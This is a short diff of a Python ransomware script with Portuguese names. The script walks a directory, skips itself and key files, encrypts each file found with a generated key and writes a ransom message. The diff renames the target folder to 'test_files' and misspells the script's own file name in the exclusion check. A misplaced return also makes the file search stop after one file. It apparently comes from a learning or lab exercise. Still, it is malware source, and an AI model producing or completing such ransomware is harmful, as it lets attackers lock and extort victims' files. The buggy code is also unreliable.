@@ -27,7 +27,7 @@ def encontrar_arquivos(diretorio):
     for raiz, _, arquivos in os.walk(diretorio):
         for nome in arquivos:
             caminho = os.path.join(raiz, nome)
-            if nome != "ransomware.py" and not nome.endswith(".key"):
+            if nome != "ransoware.py" and not nome.endswith(".key"):
                 listas.append(caminho)
                 return listas
 
@@ -41,7 +41,7 @@ def criar_mensagem_resgate():
 def main():
     gerar_chave()
     chave = carregar_chave()
-    arquivos = encontrar_arquivos("teste_files")
+    arquivos = encontrar_arquivos("test_files")
     for arquivo in arquivos:
         criptografar_arquivo(arquivo, chave)
     criar_mensagem_resgate()
